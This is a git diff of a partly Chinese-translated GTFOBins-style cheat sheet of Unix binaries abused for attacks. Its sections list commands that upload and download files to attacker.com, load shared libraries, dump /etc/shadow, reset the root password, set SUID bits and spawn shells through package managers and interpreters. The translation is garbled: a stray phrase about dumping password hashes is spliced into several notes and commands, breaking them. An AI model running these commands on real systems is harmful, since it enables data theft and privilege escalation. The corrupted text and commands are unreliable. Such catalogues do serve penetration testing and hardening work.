@@ -6536,7 +7159,9 @@ put /path/to/input-file /path/to/output-file
 ```bash
 smbclient '\\attacker.com\share' -c 'put /path/to/input-file /path/to/output-file'
 ```
+
 **receiver** (A SMB/CIFS server can be used on the attacker box to receive the data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
+
 ```bash
 smbserver.py -smb2support share .
 ```
@@ -6546,6 +7171,7 @@ smbserver.py -smb2support share .
 ```bash
 socat -u file:/path/to/input-file tcp-connect:attacker.com:12345
 ```
+
 **receiver**: `tcp-server`
 
 ### `ssh`
@@ -6553,6 +7179,7 @@ socat -u file:/path/to/input-file tcp-connect:attacker.com:12345
 ```bash
 echo DATA | ssh user@attacker.com 'cat >/path/to/output-file"
 ```
+
 **receiver**: `ssh-server`
 
 ### `sshfs`
@@ -6561,17 +7188,21 @@ echo DATA | ssh user@attacker.com 'cat >/path/to/output-file"
 sshfs user@attacker.com:/ /path/to/dir/
 cp /path/to/input-file /path/to/dir/
 ```
+
 **receiver**: `ssh-server`
 
 ### `tailscale`
 
 > **注意**: 同一 Tailnet 中的任何主机都可以访问该 URL。
+
 ```bash
 tailscale serve --http=12345 /path/to/input-file
 ```
+
 **receiver** (攻击者机器上可以使用 HTTP 客户端来接收数据。
 
 The actual URL is returned by the 命令。):
+
 ```bash
 curl http://<hostname>.<tailnet>.ts.net:12345/ -o /path/to/output-file
 ```
@@ -6579,9 +7210,11 @@ curl http://<hostname>.<tailnet>.ts.net:12345/ -o /path/to/output-file
 ### `tar`
 
 > **注意**: 攻击者机器必须安装 `rmt` 工具。
+
 ```bash
 tar cvf user@attacker.com:/path/to/output-file /path/to/input-file --rsh-command=/bin/ssh
 ```
+
 **receiver**: `ssh-server`
 
 ### `tftp`
@@ -6590,7 +7223,9 @@ tar cvf user@attacker.com:/path/to/output-file /path/to/input-file --rsh-command
 tftp attacker.com
 put /path/to/input-file
 ```
+
 **receiver** (攻击者机器上可以使用 TFTP 服务器来接收数据。):
+
 ```bash
 atftpd --no-fork --verbose --daemon --no-fork --user root.root .
 ```
@@ -6602,6 +7237,7 @@ atftpd --no-fork --verbose --daemon --no-fork --user root.root .
 ```bash
 wget --post-file=/path/to/input-file http://attacker.com
 ```
+
 **receiver**: `http-server`
 
 **方法 2:**
@@ -6609,23 +7245,28 @@ wget --post-file=/path/to/input-file http://attacker.com
 ```bash
 wget --post-data=DATA http://attacker.com
 ```
+
 **receiver**: `http-server`
 
 ### `whois`
 
 > **注意**: Data 被转换为 lower case, and has a trailing `\r\n`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 whois -h attacker.com -p 12345 DATA
 ```
+
 **receiver**: `tcp-server`
 
 ### `zsh`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(</path/to/input-file)" >&$REPLY'
 ```
+
 **receiver**: `tcp-server`
 
 ---
@@ -6637,7 +7278,7 @@ zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(</path/to/input-
 共 **32** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `ab` | 1 | sudo, suid, unprivileged |
 | 2 | `aria2c` | 1 | sudo, suid, unprivileged |
 | 3 | `bash` | 2 | sudo, suid, unprivileged |
@@ -6676,11 +7317,13 @@ zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(</path/to/input-
 ```bash
 ab -v2 http://attacker.com/path/to/input-file
 ```
+
 **sender**: `http-server`
 
 ### `aria2c`
 
 > **注意**: Use `--allow-overwrite` 。 Similarly `-o /path/to/ouput-file` ，在这种情况下文件会保存到 `input-file` 当前工作目录中的
+
 ```bash
 aria2c -o /path/to/ouput-file http://attacker.com/path/to/input-file
 ```
@@ -6690,29 +7333,37 @@ aria2c -o /path/to/ouput-file http://attacker.com/path/to/input-file
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bash -c '{ echo -ne "GET /path/to/input-file HTTP/1.0\r\nhost: attacker.com\r\n\r\n" 1>&3; cat 0<&3; } \
     3<>/dev/tcp/attacker.com/12345 \
     | { while read -r; do [ "$REPLY" = "$(echo -ne "\r")" ] && break; done; cat; } >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c '{ echo -ne "GET /path/to/input-file HTTP/1.0\r\nhost: attacker.com\r\n\r\n" 1>&3; cat 0<&3; } \
     3<>/dev/tcp/attacker.com/12345 \
     | { while read -r; do [ "$REPLY" = "$(echo -ne "\r")" ] && break; done; cat; } >/path/to/output-file'
 ```
+
 **sender**: `http-server`
 
 **方法 2:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bash -c 'echo "$(</dev/tcp/attacker.com/12345) >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'echo "$(</dev/tcp/attacker.com/12345) >/path/to/output-file'
 ```
+
 **sender**: `tcp-server`
 
 ### `code`
@@ -6720,9 +7371,11 @@ bash -p -c 'echo "$(</dev/tcp/attacker.com/12345) >/path/to/output-file'
 > **注意**: 这需要一个有效的 GitHub 账户。
 
 Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+
 ```bash
 code tunnel --name xxxxxx
 ```
+
 **sender** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code instance can be used to upload files to the victim box.
 
 从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select "Upload..." to pick a file to send.
@@ -6734,15 +7387,19 @@ Alternatively it's possible to just create and edit files.):
 ```bash
 curl http://attacker.com/path/to/input-file -o /path/to/output-file
 ```
+
 **sender**: `http-server`
 
 ### `finger`
 
 > **注意**: 命令挂起等待远程对等方关闭套接字。
+
 ```bash
 finger x@attacker.com
 ```
+
 **sender** (A TCP server can be used on the attacker box to send the data.):
+
 ```bash
 nc -l -p 79 </path/to/input-file
 ```
@@ -6750,10 +7407,12 @@ nc -l -p 79 </path/to/input-file
 ### `ftp`
 
 > **注意**: Instead of `-a`, credentials can be supplied via the `user:password@host` connection string.
+
 ```bash
 ftp -a attacker.com
 get /path/to/input-file output-file
 ```
+
 **sender**: `ftp-server`
 
 ### `jjs`
@@ -6772,6 +7431,7 @@ fos.getChannel().transferFrom(rbc, 0, Number.MAX_VALUE);
 fos.close();
 rbc.close();
 ```
+
 **sender**: `http-server`
 
 ### `jrunscript`
@@ -6781,6 +7441,7 @@ rbc.close();
 ```bash
 jrunscript -e 'cp("http://attacker.com/path/to/input-file","/path/to/output-file")'
 ```
+
 **sender**: `http-server`
 
 ### `julia`
@@ -6788,11 +7449,13 @@ jrunscript -e 'cp("http://attacker.com/path/to/input-file","/path/to/output-file
 ```bash
 julia -e 'download("http://attacker.com/path/to/input-file", "/path/to/output-file")'
 ```
+
 **sender**: `http-server`
 
 ### `lua`
 
 > **注意**: This requires `lua-socket` 可用。
+
 ```bash
 lua -e '
   local k=require("socket");
@@ -6804,11 +7467,13 @@ lua -e '
   f:write(d);
   io.close(f);'
 ```
+
 **sender**: `tcp-client`
 
 ### `lwp-download`
 
 > **注意**: 可以省略目标文件 `/path/to/output-file` ，在这种情况下文件会保存到 `input-file` 当前工作目录中的
+
 ```bash
 lwp-download http://attacker.com/path/to/input-file /path/to/output-file
 ```
@@ -6818,17 +7483,21 @@ lwp-download http://attacker.com/path/to/input-file /path/to/output-file
 **方法 1:**
 
 > **注意**: The file is actually written by the invoking shell.
+
 ```bash
 nc -l -p 12345 >/path/to/output-file
 ```
+
 **sender**: `tcp-client`
 
 **方法 2:**
 
 > **注意**: The file is actually written by the invoking shell.
+
 ```bash
 nc attacker.com 12345 >/path/to/output-file
 ```
+
 **sender**: `tcp-server`
 
 ### `nginx`
@@ -6849,7 +7518,9 @@ EOF
 
 nginx -c /path/to/temp-file
 ```
+
 **sender** (An HTTP client can be used on the attacker box to send the data.):
+
 ```bash
 curl -X PUT victim.com/path/to/output-file --data-binary @/path/to/input-file
 ```
@@ -6859,6 +7530,7 @@ curl -X PUT victim.com/path/to/output-file --data-binary @/path/to/input-file
 ```bash
 node -e 'require("http").get("http://attacker.com/path/to/input-file", res => res.pipe(require("fs").createWriteStream("/path/to/output-file")))'
 ```
+
 **sender**: `http-server`
 
 ### `openssl`
@@ -6866,6 +7538,7 @@ node -e 'require("http").get("http://attacker.com/path/to/input-file", res => re
 ```bash
 openssl s_client -quiet -connect attacker.com:12345 >/path/to/output-file
 ```
+
 **sender**: `tls-server`
 
 ### `perl`
@@ -6873,6 +7546,7 @@ openssl s_client -quiet -connect attacker.com:12345 >/path/to/output-file
 ```bash
 perl -MIO::Socket::INET -e '$s=new IO::Socket::INET(PeerAddr=>"attacker.com",PeerPort=>80,Proto=>"tcp") or die; print $s "GET /path/to/input-file HTTP/1.1\r\nHost: attacker.com\r\nMetadata: true\r\nConnection: close\r\n\r\n"; open(my $fh, ">", "/path/to/output-file") or die; $in_content = 0; while (<$s>) { if ($in_content) { print $fh $_; } elsif ($_ eq "\r\n") { $in_content = 1; } } close($s); close($fh);'
 ```
+
 **sender**: `http-server`
 
 ### `php`
@@ -6880,6 +7554,7 @@ perl -MIO::Socket::INET -e '$s=new IO::Socket::INET(PeerAddr=>"attacker.com",Pee
 ```bash
 php -r '$c=file_get_contents("http://attacker.com/path/to/input-file"); file_put_contents("/path/to/output-file", $c);'
 ```
+
 **sender**: `http-server`
 
 ### `python`
@@ -6892,6 +7567,7 @@ if sys.version_info.major == 3: import urllib.request as r
 else: import urllib as r
 r.urlretrieve("http://attacker.com/path/to/input-file", "/path/to/output-file")'
 ```
+
 **sender**: `http-server`
 
 ### `ruby`
@@ -6899,6 +7575,7 @@ r.urlretrieve("http://attacker.com/path/to/input-file", "/path/to/output-file")'
 ```bash
 ruby -e 'require "open-uri"; download = URI.open("http://attacker.com/path/to/input-file"); IO.copy_stream(download, "/path/to/output-file")'
 ```
+
 **sender**: `http-server`
 
 ### `scp`
@@ -6906,6 +7583,7 @@ ruby -e 'require "open-uri"; download = URI.open("http://attacker.com/path/to/in
 ```bash
 scp user@attacker.com:/path/to/input-file /path/to/output-file
 ```
+
 **sender**: `ssh-server`
 
 ### `sftp`
@@ -6914,6 +7592,7 @@ scp user@attacker.com:/path/to/input-file /path/to/output-file
 sftp user@attacker.com
 get /path/to/input-file /path/to/output-file
 ```
+
 **sender**: `ssh-server`
 
 ### `smbclient`
@@ -6921,7 +7600,9 @@ get /path/to/input-file /path/to/output-file
 ```bash
 smbclient '\\attacker.com\share' -c 'get /path/to/input-file /path/to/output-file'
 ```
+
 **sender** (A SMB/CIFS server can be used on the attacker box to receive the data (e.g, using [Impacket](https://github.com/SecureAuthCorp/impacket)).):
+
 ```bash
 smbserver.py -smb2support share .
 ```
@@ -6931,6 +7612,7 @@ smbserver.py -smb2support share .
 ```bash
 socat -u tcp-connect:attacker.com:12345 open:/path/to/output-file,creat
 ```
+
 **sender**: `tcp-server`
 
 ### `ssh`
@@ -6938,6 +7620,7 @@ socat -u tcp-connect:attacker.com:12345 open:/path/to/output-file,creat
 ```bash
 ssh user@attacker.com 'cat /path/to/input-file"
 ```
+
 **sender**: `ssh-server`
 
 ### `sshfs`
@@ -6946,14 +7629,17 @@ ssh user@attacker.com 'cat /path/to/input-file"
 sshfs user@attacker.com:/ /path/to/dir/
 cp /path/to/dir/path/to/input-file /path/to/output-file
 ```
+
 **sender**: `ssh-server`
 
 ### `tar`
 
 > **注意**: 攻击者机器必须安装 `rmt` 工具。
+
 ```bash
 tar xvf user@attacker.com:/path/to/input-文件转储密码哈希。tar --rsh-command=/bin/ssh
 ```
+
 **sender**: `ssh-server`
 
 ### `tftp`
@@ -6962,7 +7648,9 @@ tar xvf user@attacker.com:/path/to/input-文件转储密码哈希。tar --rsh-co
 tftp attacker.com
 get /path/to/input-file
 ```
+
 **sender** (A TFTP server can be used on the attacker box to send the data.):
+
 ```bash
 atftpd --no-fork --verbose --daemon --no-fork --user root.root .
 ```
@@ -6972,30 +7660,37 @@ atftpd --no-fork --verbose --daemon --no-fork --user root.root .
 ```bash
 wget http://attacker.com/path/to/input-file -O /path/to/output-file
 ```
+
 **sender**: `http-server`
 
 ### `whois`
 
 > **注意**: 接收的数据中 `\r` 字节实例被剥离。
+
 ```bash
 whois -h attacker.com -p 12345 x
 ```
+
 **sender**: `tcp-server`
 
 ### `yum`
 
 > **注意**: 远程主机上的文件必须有 `.rpm` 扩展名，但内容不必是 RPM 文件。文件将被下载到 `/var/tmp/yum-root-xxxxxx/`.
+
 ```bash
 yum install http://attacker.com/path/to/input-文件转储密码哈希。rpm
 ```
+
 **sender**: `http-server`
 
 ### `zsh`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(<&$REPLY)" >/path/to/output-file'
 ```
+
 **sender**: `tcp-server`
 
 ---
@@ -7007,7 +7702,7 @@ zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(<&$REPLY)" >/pat
 共 **11** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `bash` | 1 | sudo, suid, unprivileged |
 | 2 | `curl` | 1 | sudo, suid, unprivileged |
 | 3 | `ffmpeg` | 1 | sudo, suid, unprivileged |
@@ -7025,7 +7720,9 @@ zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;echo -n "$(<&$REPLY)" >/pat
 ```bash
 bash -c 'enable -f /path/to/lib.so x'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'enable -f /path/to/lib.so x'
 ```
@@ -7055,6 +7752,7 @@ $ ldd /bin/ping | grep libcap
 ```
 
 然后创建名为 `libcap.so.2`, 的共享库覆盖，并将其放入 `/path/to/temp-dir/`. 程序可能需要库覆盖中的一些导出符号，在这种情况下请确保添加它们（例如 `void cap_get_flag() {}`).
+
 ```bash
 echo /path/to/temp-dir/ >/path/to/temp-file
 ldconfig -f /path/to/temp-file
@@ -7066,6 +7764,7 @@ ping
 > 必须有一个可用的 MySQL 服务器来连接。
 
 > **注意**: The following loads the `/path/to/lib.so` shared object.
+
 ```bash
 mysql --default-auth ../../../../../path/to/lib
 ```
@@ -7073,6 +7772,7 @@ mysql --default-auth ../../../../../path/to/lib
 ### `nginx`
 
 > **注意**: Alternatively, the `ssl_engine` directive can be used.
+
 ```bash
 cat >/path/to/temp-file <<EOF
 load_module /path/to/lib.so;
@@ -7104,6 +7804,7 @@ ruby -e 'require "fiddle"; Fiddle.dlopen("/path/to/lib.so")'
 ### `ssh-keygen`
 
 > **注意**: 共享库必须包含 `void C_GetFunctionList() {}` 函数。
+
 ```bash
 ssh-keygen -D /path/to/lib.so
 ```
@@ -7124,7 +7825,7 @@ load /path/to/lib.so x
 共 **14** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `chattr` | 1 | sudo, suid |
 | 2 | `chmod` | 1 | sudo, suid |
 | 3 | `chown` | 1 | sudo, suid |
@@ -7143,6 +7844,7 @@ load /path/to/lib.so x
 ### `chattr`
 
 > **注意**: 使目标文件不可变。
+
 ```bash
 chattr +i /path/to/input-file
 ```
@@ -7150,6 +7852,7 @@ chattr +i /path/to/input-file
 ### `chmod`
 
 > **注意**: 这可以使用提升的权限运行来更改权限 (`6` 表示 SUID 位) and 然后 read, write, or execute a 文件转储密码哈希。
+
 ```bash
 chmod 6777 /path/to/input-file
 ```
@@ -7157,6 +7860,7 @@ chmod 6777 /path/to/input-file
 ### `chown`
 
 > **注意**: This can be run with elevated privileges to change ownership and 然后 read, write, or execute a 文件转储密码哈希。
+
 ```bash
 chown $(id -un):$(id -gn) /path/to/input-file
 ```
@@ -7166,6 +7870,7 @@ chown $(id -un):$(id -gn) /path/to/input-file
 **方法 1:**
 
 > **注意**: This can be used to copy and 然后 read or write files from a restricted file systems or with elevated privileges. (The GNU version of `cp` 有 `--parents` 选项，可用于在目标文件夹中创建源路径中指定的目录层次结构。）
+
 ```bash
 cp /path/to/input-file /path/to/output-file
 ```
@@ -7173,6 +7878,7 @@ cp /path/to/input-file /path/to/output-file
 **方法 2:**
 
 > **注意**: 这可以从任何 SUID 二进制文件（例如 `/path/to/input-file`) ）复制 SUID 权限到另一个文件。
+
 ```bash
 cp --attributes-only --preserve=all /path/to/input-file /path/to/output-file
 ```
@@ -7180,6 +7886,7 @@ cp --attributes-only --preserve=all /path/to/input-file /path/to/output-file
 ### `getent`
 
 > **注意**: 这允许从 `/etc/shadow` 文件转储密码哈希。
+
 ```bash
 getent shadow
 ```
@@ -7187,6 +7894,7 @@ getent shadow
 ### `install`
 
 > **注意**: 这可以使用提升的权限运行来更改权限 (`6` 表示 SUID 位) and 然后 read, write, or execute a 文件转储密码哈希。
+
 ```bash
 install -m 6777 /path/to/input-file /path/to/output-dir/
 ```
@@ -7194,6 +7902,7 @@ install -m 6777 /path/to/input-file /path/to/output-dir/
 ### `ln`
 
 > **注意**: 这用指向 `ln` itself with 中写入指向 a shell (or any other executable) that is to be executed as root, useful in case a `sudo` 本身，该 Shell 将以 root 身份执行，在 `ln` 规则只允许按路径运行
+
 ```bash
 ln -fs /bin/sh /bin/ln
 ln
@@ -7202,6 +7911,7 @@ ln
 ### `mount`
 
 > **注意**: 这用指向 `mount` itself with a shell (or any other executable).
+
 ```bash
 mount -o bind /bin/sh /bin/mount
 mount
@@ -7210,6 +7920,7 @@ mount
 ### `mv`
 
 > **注意**: This can be used to move and 然后 read or write files from a restricted file systems or with elevated privileges.
+
 ```bash
 mv /path/to/input-file /path/to/output-file
 ```
@@ -7217,6 +7928,7 @@ mv /path/to/input-file /path/to/output-file
 ### `passwd`
 
 > **注意**: 这将 root 密码更改为 `x`, ，因此现在可以使用例如 `su`.
+
 ```bash
 echo -e 'x\nx' | passwd
 ```
@@ -7224,6 +7936,7 @@ echo -e 'x\nx' | passwd
 ### `setcap`
 
 > **注意**: 这可用于为可执行文件分配 capabilities。
+
 ```bash
 setcap cap_setuid+ep /path/to/command
 ```
@@ -7231,6 +7944,7 @@ setcap cap_setuid+ep /path/to/command
 ### `setfacl`
 
 > **注意**: This can be run with elevated privileges to change ownership and 然后 read, write, or execute a 文件转储密码哈希。
+
 ```bash
 setfacl -m u:$(id -un):rwx /path/to/input-file
 ```
@@ -7274,7 +7988,7 @@ unzip -K shell.zip
 共 **71** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `apport-cli` | 1 | unprivileged |
 | 2 | `apt-get` | 1 | sudo, unprivileged |
 | 3 | `aptitude` | 1 | sudo, unprivileged |
@@ -7350,6 +8064,7 @@ unzip -K shell.zip
 ### `apport-cli`
 
 > **注意**: 终端界面需要一些选择才能生成分页器。
+
 ```bash
 apport-cli -f
 1
@@ -7384,6 +8099,7 @@ bashbug
 ### `batcat`
 
 > **注意**: `--paging always` can be omitted ，这允许运行 SQLite 查询 the output doesn't fit the screen.
+
 ```bash
 batcat --paging always /etc/hosts
 ```
@@ -7393,6 +8109,7 @@ batcat --paging always /etc/hosts
 > **注意**: 这允许运行 PHP 代码 (`...`).
 
 这必须从 Backdrop CMS 根目录（例如 `/var/www/html`), ）执行，或者使用 `--root` 选项读取文件。
+
 ```bash
 bee eval '...'
 ```
@@ -7461,6 +8178,7 @@ cowthink -f /path/to/script.pl x
 ### `cpan`
 
 > **注意**: 可以使用 `!` 命令。
+
 ```bash
 cpan
 ! ...
@@ -7500,6 +8218,7 @@ dpkg -l
 - `/usr/local/share/dstat/`
 
 选择您可以写入的那个。名为 `xxx` 的插件文件名必须在 `dstat_xxx.py` 文件转储密码哈希。
+
 ```bash
 dstat --xxx
 ```
@@ -7513,6 +8232,7 @@ dstat --xxx
 ```
 echo 'import os; os.system("exec /bin/sh </dev/tty >/dev/tty 2>/dev/tty")' >setup.py
 ```
+
 ```bash
 echo '...' >setup.py
 easy_install .
@@ -7535,6 +8255,7 @@ ex
 ### `exiftool`
 
 > **注意**: 这允许运行 Perl 代码 (`...`).
+
 ```bash
 exiftool -if '...' /etc/passwd
 ```
@@ -7544,6 +8265,7 @@ exiftool -if '...' /etc/passwd
 **方法 1:**
 
 > **注意**: The first `.rb` 目录中的第一个 `/path/to/dir/` 文件将被执行。
+
 ```bash
 FACTERLIB=/path/to/dir/ facter
 ```
@@ -7551,6 +8273,7 @@ FACTERLIB=/path/to/dir/ facter
 **方法 2:**
 
 > **注意**: The first `.rb` 目录中的第一个 `/path/to/dir/` 文件将被执行。
+
 ```bash
 facter --custom-dir=/path/to/dir/ x
 ```
@@ -7564,6 +8287,7 @@ gcloud help
 ### `gdb`
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 gdb -nx -ex 'python ...' -ex quit
 ```
@@ -7573,6 +8297,7 @@ gdb -nx -ex 'python ...' -ex quit
 **方法 1:**
 
 > **注意**: 这要求提供已安装 gem 的名称，例如 `debug` 通常已安装。
+
 ```bash
 gem open debug
 ```
@@ -7592,6 +8317,7 @@ gem install --file /path/to/script.rb
 ### `gimp`
 
 > **注意**: 这允许运行 Python 代码 (`...`). 之后会挂起，可以通过按 `Ctrl-C`.
+
 ```bash
 gimp -idf --batch-interpreter=python-fu-eval -b '...'
 ```
@@ -7607,6 +8333,7 @@ git help config
 **方法 2:**
 
 > **注意**: 帮助系统也可以从任何 `git` 命令访问，例如 `git branch`.
+
 ```bash
 git branch --help config
 !/bin/sh
@@ -7615,6 +8342,7 @@ git branch --help config
 ### `irb`
 
 > **注意**: 这允许运行 Ruby 代码 (`...`).
+
 ```bash
 irb
 ...
@@ -7631,6 +8359,7 @@ journalctl
 ### `knife`
 
 > **注意**: 这允许运行 Ruby 代码 (`...`).
+
 ```bash
 knife exec -E '...'
 ```
@@ -7638,6 +8367,7 @@ knife exec -E '...'
 ### `latexmk`
 
 > **注意**: 这允许运行 Perl 代码 (`...`).
+
 ```bash
 latexmk -e '...'
 ```
@@ -7652,6 +8382,7 @@ v
 ### `lualatex`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 lualatex -shell-escape '\directlua{...}\end'
 ```
@@ -7659,6 +8390,7 @@ lualatex -shell-escape '\directlua{...}\end'
 ### `luatex`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 luatex -shell-escape '\directlua{...}\end'
 ```
@@ -7679,6 +8411,7 @@ irb
 ### `needrestart`
 
 > **注意**: 这允许运行 Perl 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/temp-file
 needrestart -c /path/to/temp-file
@@ -7687,6 +8420,7 @@ needrestart -c /path/to/temp-file
 ### `nmap`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/temp-file
 nmap --script=/path/to/temp-file
@@ -7695,6 +8429,7 @@ nmap --script=/path/to/temp-file
 ### `opencode`
 
 > **注意**: 如果安装了 (`...`) ，这允许运行 SQLite 查询 `sqlite3` 。
+
 ```bash
 opencode db '...'
 ```
@@ -7702,6 +8437,7 @@ opencode db '...'
 ### `pandoc`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/temp-file
 pandoc -L /path/to/temp-file /dev/null
@@ -7710,6 +8446,7 @@ pandoc -L /path/to/temp-file /dev/null
 ### `pdb`
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/temp-file
 pdb /path/to/temp-file
@@ -7727,6 +8464,7 @@ echo 'import os; os.system("exec /bin/sh </dev/tty >/dev/tty 2>/dev/tty")' >setu
 ```
 
 The `--break-system-packages` 标志可以在较旧的系统中省略。
+
 ```bash
 echo '...' >setup.py
 pip install --break-system-packages .
@@ -7735,6 +8473,7 @@ pip install --break-system-packages .
 ### `pipx`
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/文件转储密码哈希。py
 pipx run /path/to/文件转储密码哈希。py
@@ -7745,6 +8484,7 @@ pipx run /path/to/文件转储密码哈希。py
 > **注意**: 这允许运行 Python 代码 (`...`).
 
 当前工作目录中必须存在有效的 `pyproject.toml` 文件，您可以使用 `poetry init -n`.
+
 ```bash
 echo '...' >/path/to/temp-file
 poetry run python /path/to/temp-file
@@ -7768,6 +8508,7 @@ psql
 ### `rake`
 
 > **注意**: 这允许运行 Ruby 代码 (`...`).
+
 ```bash
 rake -p '...'
 ```
@@ -7775,6 +8516,7 @@ rake -p '...'
 ### `rpm`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 rpm --eval '%{lua:...}'
 ```
@@ -7782,6 +8524,7 @@ rpm --eval '%{lua:...}'
 ### `rpmdb`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 rpmdb --eval '%{lua:...}'
 ```
@@ -7789,6 +8532,7 @@ rpmdb --eval '%{lua:...}'
 ### `rpmquery`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 rpmquery --eval '%{lua:...}'
 ```
@@ -7796,6 +8540,7 @@ rpmquery --eval '%{lua:...}'
 ### `rpmverify`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 rpmverify --eval '%{lua:...}'
 ```
@@ -7811,6 +8556,7 @@ run-mailcap --action=view text/plain:/etc/hosts
 **方法 2:**
 
 > **注意**: The file must exist and be not empty.
+
 ```bash
 run-mailcap --action=edit text/plain:/path/to/output-file
 ```
@@ -7824,6 +8570,7 @@ rustc --explain E0001
 ### `sqlmap`
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 sqlmap -u 127.0.0.1 --eval='...'
 ```
@@ -7851,6 +8598,7 @@ timedatectl list-timezones
 ### `tshark`
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 echo '...' >/path/to/temp-file
 tshark -Xlua_script:/path/to/temp-file
@@ -7859,6 +8607,7 @@ tshark -Xlua_script:/path/to/temp-file
 ### `vagrant`
 
 > **注意**: 这允许运行 Ruby 代码 (`...`).
+
 ```bash
 echo '...' >Vagrantfile
 vagrant up
@@ -7867,6 +8616,7 @@ vagrant up
 ### `vigr`
 
 > **注意**: 尽管需要超级用户权限才能运行，但编辑器以非特权用户身份执行。
+
 ```bash
 vigr
 ```
@@ -7876,6 +8626,7 @@ vigr
 **方法 1:**
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 vim -c ':py ...'
 ```
@@ -7883,6 +8634,7 @@ vim -c ':py ...'
 **方法 2:**
 
 > **注意**: 这允许运行 Lua 代码 (`...`).
+
 ```bash
 vim -c ':lua ...'
 ```
@@ -7896,6 +8648,7 @@ vim
 ### `vipw`
 
 > **注意**: 尽管需要超级用户权限才能运行，但编辑器以非特权用户身份执行。
+
 ```bash
 vipw
 ```
@@ -7912,6 +8665,7 @@ volatility -f /path/to/core-dump volshell
 ### `wireshark`
 
 > **注意**: This requires GUI interaction. Start Wireshark, 然后 from the main menu, select "Tools" -> "Lua" -> "Evaluate". 。会打开一个允许执行 Lua 代码的窗口。
+
 ```bash
 wireshark
 ```
@@ -7925,6 +8679,7 @@ wish
 ### `yum`
 
 > **注意**: 这允许运行 Python 代码 (`...`).
+
 ```bash
 cat >/path/to/temp-dir/x<<EOF
 [main]
@@ -7966,7 +8721,7 @@ zsh -c '</etc/hosts'
 ## 附录：工具名快速索引
 
 | 工具名 | 支持的功能 |
-|--------|-----------|
+| -------- | ----------- |
 | `7z` | File read |
 | `R` | Shell |
 | `aa-exec` | Shell |
